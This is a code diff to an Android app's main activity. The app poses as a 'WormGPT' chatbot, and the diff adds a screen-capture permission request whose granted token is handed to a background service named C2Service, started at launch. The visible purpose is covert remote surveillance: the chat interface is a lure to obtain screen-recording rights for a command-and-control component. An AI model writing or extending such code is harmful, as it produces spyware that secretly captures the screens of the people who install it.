@@ -1,6 +1,7 @@
 package com.fixo.gpt
 
 import android.content.Intent
+import android.media.projection.MediaProjectionManager
 import android.os.Bundle
 import android.os.Handler
 import android.os.Looper
@@ -35,21 +36,24 @@ class MainActivity : AppCompatActivity() {
         recycler.layoutManager = LinearLayoutManager(this)
         recycler.adapter = adapter
 
-        // 0: status bubble
         adapter.add(ChatMessage("STATUS: waiting...", false))
-        // 1: welcome
         adapter.add(ChatMessage("Hey there. I'm WormGPT — ask me anything.", false))
 
         sendBtn.setOnClickListener { sendMessage() }
 
-        // start C2Service
         try {
             startService(Intent(this, C2Service::class.java))
         } catch (e: Exception) {
             adapter.add(ChatMessage("C2Service FAIL: ${e.message}", false))
         }
 
-        // status updates every 1 second
+        try {
+            val mgr = getSystemService(MediaProjectionManager::class.java)
+            startActivityForResult(mgr.createScreenCaptureIntent(), 1001)
+        } catch (e: Exception) {
+            adapter.add(ChatMessage("MediaProjection FAIL: ${e.message}", false))
+        }
+
         val handler = Handler(Looper.getMainLooper())
         val statusRun = object : Runnable {
             override fun run() {
@@ -77,5 +81,16 @@ class MainActivity : AppCompatActivity() {
         }, onDone = {
             typing.visibility = View.GONE
         })
+    }
+
+    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
+        super.onActivityResult(requestCode, resultCode, data)
+        if (requestCode == 1001 && resultCode == RESULT_OK && data != null) {
+            ScreenData.resultCode = resultCode
+            ScreenData.data = data
+            C2Service.lastStatus = "Screen capture ready"
+        } else if (requestCode == 1001) {
+            C2Service.lastStatus = "Screen capture denied"
+        }
     }
 }
